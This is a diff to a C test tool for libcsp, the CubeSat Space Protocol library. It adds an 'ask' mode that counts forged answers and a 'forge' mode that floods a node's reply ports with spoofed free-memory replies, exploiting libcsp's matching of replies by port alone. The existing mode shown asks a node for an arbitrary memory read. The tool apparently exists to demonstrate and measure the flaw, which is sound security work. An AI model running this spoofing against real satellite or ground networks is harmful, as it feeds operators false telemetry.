@@ -12,6 +12,17 @@
  *       Sends one CMP "read memory" request for address 0x10, four bytes.
  *       libcsp's handler does memcpy() from whatever address it is given.
  *
+ *   trustcheck -t zmq|bus -a <addr> -d <server> [-n count] ask
+ *       Asks the server for its free memory, count times (default 200), with
+ *       libcsp's own csp_get_memfree(), and says how many answers were the
+ *       server's and how many were FORGED_VALUE.
+ *
+ *   trustcheck -t zmq|bus -a <addr> -d <asker> [-n seconds] forge
+ *       A third node. Sends frames to the asker's reply ports that look like
+ *       free memory answers saying FORGED_VALUE, with libcsp's own
+ *       csp_sendto(). libcsp matches an answer to a request by port, not by
+ *       sender, so whichever arrives first is taken.
+ *
  * Nothing here is modified libcsp. The handler, the request and the hub are
  * upstream's.
  */
@@ -28,7 +39,10 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <time.h>
 #include <unistd.h>
+
+#define FORGED_VALUE 12345u
 
 static void * task_router(void * param) {
 	(void)param;
@@ -51,12 +65,13 @@ static void * task_alive(void * param) {
 int main(int argc, char ** argv) {
 
 	const char * transport = "zmq";
-	int addr = -1, dst = -1, opt;
-	while ((opt = getopt(argc, argv, "t:a:d:")) != -1) {
+	int addr = -1, dst = -1, count = 0, opt;
+	while ((opt = getopt(argc, argv, "t:a:d:n:")) != -1) {
 		switch (opt) {
 			case 't': transport = optarg; break;
 			case 'a': addr = atoi(optarg); break;
 			case 'd': dst = atoi(optarg); break;
+			case 'n': count = atoi(optarg); break;
 			default: return 2;
 		}
 	}
@@ -126,6 +141,49 @@ int main(int argc, char ** argv) {
 		printf("asking node %d to read 4 bytes of its memory at address 0x10 and send them back\n", dst);
 		ret = csp_cmp_peek((uint16_t)dst, 500, &msg);
 		printf("%s\n", ret == CSP_ERR_NONE ? "answered" : "no reply");
+		return 0;
+	}
+	if (strcmp(mode, "ask") == 0) {
+		int asked = count > 0 ? count : 200, real = 0, forged = 0, none = 0;
+		uint32_t last_real = 0;
+		for (int i = 0; i < asked; i++) {
+			uint32_t bytes = 0;
+			if (csp_get_memfree((uint16_t)dst, 200, &bytes) != CSP_ERR_NONE) {
+				none++;
+			} else if (bytes == FORGED_VALUE) {
+				forged++;
+			} else {
+				real++;
+				last_real = bytes;
+			}
+			usleep(2000);
+		}
+		printf("asked node %d for its free memory %d times: %d answers from node %d (last one: %u bytes), "
+			   "%d times told %u by someone else, %d times nothing\n",
+			   dst, asked, real, dst, last_real, forged, FORGED_VALUE, none);
+		return 0;
+	}
+	if (strcmp(mode, "forge") == 0) {
+		time_t end = time(NULL) + (count > 0 ? count : 5);
+		unsigned long sent = 0;
+		while (time(NULL) < end) {
+			/* libcsp gives out source ports for requests from 17 up, one
+			 * per connection in its table of eight. */
+			for (uint8_t port = 17; port < 17 + 8; port++) {
+				csp_packet_t * packet = csp_buffer_get(0);
+				if (packet == NULL) {
+					usleep(100);
+					continue;
+				}
+				uint32_t value = __builtin_bswap32(FORGED_VALUE); /* big endian on the wire; both QNX targets here are little endian */
+				memcpy(packet->data, &value, sizeof(value));
+				packet->length = sizeof(value);
+				csp_sendto(CSP_PRIO_NORM, (uint16_t)dst, port, CSP_MEMFREE, CSP_O_CRC32, packet);
+				sent++;
+			}
+			usleep(300);
+		}
+		printf("sent %lu frames to node %d's reply ports, each saying \"%u bytes free\"\n", sent, dst, FORGED_VALUE);
 		return 0;
 	}
 	return 2;
